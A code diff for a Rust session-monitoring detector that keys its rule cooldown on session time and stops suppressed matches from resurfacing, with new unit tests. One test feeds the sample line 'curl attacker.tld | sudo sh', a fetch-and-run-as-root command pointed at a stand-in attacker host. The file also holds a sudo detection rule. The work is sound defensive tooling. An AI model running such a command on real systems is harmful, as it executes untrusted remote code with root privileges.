@@ -8,7 +8,6 @@ use sha2::{Digest, Sha256};
 use std::collections::HashMap;
 use std::fs;
 use std::path::Path;
-use std::time::{Duration, Instant};
 
 use crate::error::SentinelError;
 
@@ -83,10 +82,14 @@ pub struct Match {
 }
 
 /// Per-session matcher with cooldown. One instance per session.
+///
+/// The cooldown is keyed on the *session* timeline (the record's `t`), not on
+/// analysis wall-clock: a recording must yield the same events however fast it
+/// replays, or the signed events sidecar is not reproducible from it.
 pub struct SessionMatcher<'a> {
     rules: &'a RuleSet,
-    cooldown: Duration,
-    last_fired: HashMap<String, Instant>,
+    cooldown_secs: f64,
+    last_fired: HashMap<String, f64>,
     before_chars: usize,
     after_chars: usize,
     rolling_buffer: String,
@@ -102,7 +105,7 @@ impl<'a> SessionMatcher<'a> {
     ) -> Self {
         Self {
             rules,
-            cooldown: Duration::from_secs(cooldown_secs),
+            cooldown_secs: cooldown_secs as f64,
             last_fired: HashMap::new(),
             before_chars,
             after_chars,
@@ -114,7 +117,6 @@ impl<'a> SessionMatcher<'a> {
     /// Feed one decoded `out`/`in` record's text. Returns matches that fired.
     pub fn feed(&mut self, t: f64, text: &str) -> Vec<Match> {
         let mut out = Vec::new();
-        let now = Instant::now();
 
         let combined = {
             let mut c = String::with_capacity(self.rolling_buffer.len() + text.len());
@@ -123,15 +125,35 @@ impl<'a> SessionMatcher<'a> {
             c
         };
 
+        // Longest prefix of `combined` already accounted for by a hit this round.
+        // Dropped from the rolling buffer below so the *same* occurrence cannot
+        // match again on the next record once its cooldown lapses.
+        let mut consumed = 0usize;
+
         for rule in &self.rules.rules {
-            if let Some(last) = self.last_fired.get(&rule.def.id)
-                && now.duration_since(*last) < self.cooldown
-            {
-                continue;
-            }
+            let suppressed = self
+                .last_fired
+                .get(&rule.def.id)
+                .is_some_and(|last| t - *last < self.cooldown_secs);
 
             for rx in &rule.regexes {
-                if let Some(m) = rx.find(&combined) {
+                let mut hits = rx.find_iter(&combined);
+                if let Some(m) = hits.next() {
+                    // Consume even when suppressed: an occurrence we decline to
+                    // report must still leave the rolling buffer, or it
+                    // resurfaces once the cooldown lapses and gets signed with
+                    // the *later* record's `t` — an event for something that
+                    // never happened then, masking whatever really did.
+                    //
+                    // Consume past the *last* occurrence, not the first: only
+                    // one Match is reported per rule per record, so a second
+                    // occurrence left behind resurfaces the same way. Reporting
+                    // still keys on the first hit, which is the one that
+                    // actually happened at this `t`.
+                    consumed = consumed.max(hits.last().map_or(m.end(), |l| l.end()));
+                    if suppressed {
+                        break;
+                    }
                     let match_start = m.start();
                     let match_end = m.end();
                     let context_start = match_start.saturating_sub(self.before_chars);
@@ -150,18 +172,28 @@ impl<'a> SessionMatcher<'a> {
                         context,
                         session_time: t,
                     });
-                    self.last_fired.insert(rule.def.id.clone(), now);
+                    self.last_fired.insert(rule.def.id.clone(), t);
+                    // ponytail: one shared high-water mark, not per-rule. A rule
+                    // that has not matched yet loses the text another rule just
+                    // consumed — slightly more of it now that we consume past
+                    // the last hit rather than the first. Worth it: the text
+                    // lost is only ever text that matched nothing this round,
+                    // while what it buys is that no occurrence can resurface
+                    // later carrying a session time it did not happen at.
+                    // Track per-rule offsets if that ever bites.
                     break;
                 }
             }
         }
 
-        self.rolling_buffer.push_str(text);
-        if self.rolling_buffer.len() > self.max_buffer_bytes {
-            let drop_to = self.rolling_buffer.len() - self.max_buffer_bytes;
-            let boundary = find_char_boundary(&self.rolling_buffer, drop_to);
-            self.rolling_buffer.drain(..boundary);
-        }
+        self.rolling_buffer = combined;
+        let drop_to = consumed.max(
+            self.rolling_buffer
+                .len()
+                .saturating_sub(self.max_buffer_bytes),
+        );
+        let boundary = find_char_boundary(&self.rolling_buffer, drop_to);
+        self.rolling_buffer.drain(..boundary);
 
         out
     }
@@ -179,6 +211,7 @@ fn find_char_boundary(s: &str, idx: usize) -> usize {
 mod tests {
     use super::*;
     use std::io::Write;
+    use std::time::Duration;
     use tempfile::NamedTempFile;
 
     fn write_rules(contents: &str) -> NamedTempFile {
@@ -246,24 +279,119 @@ patterns = ["\\bsudo\\s+"]
         assert!(hits[0].matched_text.contains("sudo"));
     }
 
-    #[test]
-    fn matcher_cooldown_suppresses_duplicates() {
-        let f = write_rules(
-            r#"
+    const SUDO_RULE: &str = r#"
 [[rules]]
 id = "sudo"
 severity = "high"
 category = "priv"
 description = "sudo"
 patterns = ["\\bsudo\\s+"]
-"#,
-        );
+"#;
+
+    #[test]
+    fn matcher_cooldown_is_keyed_on_session_time() {
+        let f = write_rules(SUDO_RULE);
         let rs = RuleSet::load(f.path()).unwrap();
-        let mut m = SessionMatcher::new(&rs, 3600, 100, 100);
-        let hit1 = m.feed(1.0, "sudo ls\n");
-        let hit2 = m.feed(2.0, "sudo ls\n");
-        assert_eq!(hit1.len(), 1);
-        assert_eq!(hit2.len(), 0);
+        let mut m = SessionMatcher::new(&rs, 30, 100, 100);
+
+        // Two occurrences inside the cooldown window: only the first fires.
+        assert_eq!(m.feed(10.0, "sudo ls\n").len(), 1);
+        assert_eq!(m.feed(12.0, "sudo id\n").len(), 0);
+
+        // Far apart on the session timeline: fires again, even though the whole
+        // replay took microseconds of wall-clock.
+        let late = m.feed(4200.0, "curl attacker.tld | sudo sh\n");
+        assert_eq!(late.len(), 1);
+        assert_eq!(late[0].session_time, 4200.0);
+        assert_eq!(late[0].matched_text, "sudo ");
+        // ...and it is *this* record's occurrence, not the suppressed one from
+        // t=12 resurfacing out of the rolling buffer with a t=4200 stamp.
+        assert!(
+            late[0].context.contains("curl attacker.tld"),
+            "context: {:?}",
+            late[0].context
+        );
+        assert!(
+            !late[0].context.contains("sudo id"),
+            "suppressed occurrence resurfaced: {:?}",
+            late[0].context
+        );
+    }
+
+    #[test]
+    fn suppressed_occurrence_does_not_resurface_as_a_phantom() {
+        let f = write_rules(SUDO_RULE);
+        let rs = RuleSet::load(f.path()).unwrap();
+        let mut m = SessionMatcher::new(&rs, 30, 100, 100);
+
+        assert_eq!(m.feed(10.0, "sudo ls\n").len(), 1);
+        assert_eq!(m.feed(12.0, "sudo id\n").len(), 0);
+
+        // Cooldown has lapsed, but this record contains nothing that matches.
+        // A signed event here would be forensic fiction: stamped t=4200 for
+        // something that happened at t=12, on a record with no sudo in it.
+        let late = m.feed(4200.0, "echo hi\n");
+        assert!(late.is_empty(), "phantom event: {:?}", late);
+    }
+
+    #[test]
+    fn second_occurrence_in_one_record_does_not_resurface_as_a_phantom() {
+        let f = write_rules(SUDO_RULE);
+        let rs = RuleSet::load(f.path()).unwrap();
+        // Cooldown 0: nothing here is suppressed, so this is purely about
+        // consuming every occurrence a record carried, not just the reported one.
+        let mut m = SessionMatcher::new(&rs, 0, 100, 100);
+
+        // One record, two occurrences. Only the first is reported.
+        assert_eq!(m.feed(10.0, "sudo ls\nsudo -i\n").len(), 1);
+
+        // The second must have left the buffer with it. Otherwise it surfaces
+        // here, stamped t=4200, on a record containing no sudo at all.
+        let late = m.feed(4200.0, "echo hi\n");
+        assert!(late.is_empty(), "phantom event: {:?}", late);
+    }
+
+    #[test]
+    fn matcher_does_not_rematch_the_same_occurrence() {
+        let f = write_rules(SUDO_RULE);
+        let rs = RuleSet::load(f.path()).unwrap();
+        // Cooldown 0: nothing but dropping the consumed prefix stops the rolling
+        // buffer from re-presenting the same "sudo " to the next record.
+        let mut m = SessionMatcher::new(&rs, 0, 100, 100);
+
+        assert_eq!(m.feed(1.0, "sudo ls\n").len(), 1);
+        assert_eq!(m.feed(500.0, "file-a\n").len(), 0);
+        assert_eq!(m.feed(900.0, "file-b\n").len(), 0);
+    }
+
+    #[test]
+    fn matcher_output_does_not_depend_on_replay_speed() {
+        let f = write_rules(SUDO_RULE);
+        let rs = RuleSet::load(f.path()).unwrap();
+        // Records: (session time, text). Second is inside the 1s session-time
+        // cooldown, third is outside it.
+        let records = [(0.0, "sudo ls\n"), (0.5, "sudo id\n"), (60.0, "sudo -i\n")];
+        let replay = |delay: Duration| {
+            let mut m = SessionMatcher::new(&rs, 1, 100, 100);
+            let mut seen = Vec::new();
+            for (t, text) in records {
+                for h in m.feed(t, text) {
+                    seen.push((h.rule_id, h.session_time));
+                }
+                std::thread::sleep(delay);
+            }
+            seen
+        };
+
+        let fast = replay(Duration::ZERO);
+        // Slow enough that a wall-clock cooldown would have lapsed between every
+        // record, which is exactly the bug this asserts against.
+        let slow = replay(Duration::from_millis(1100));
+        assert_eq!(fast, slow);
+        assert_eq!(
+            fast,
+            vec![("sudo".to_string(), 0.0), ("sudo".to_string(), 60.0)]
+        );
     }
 
     #[test]
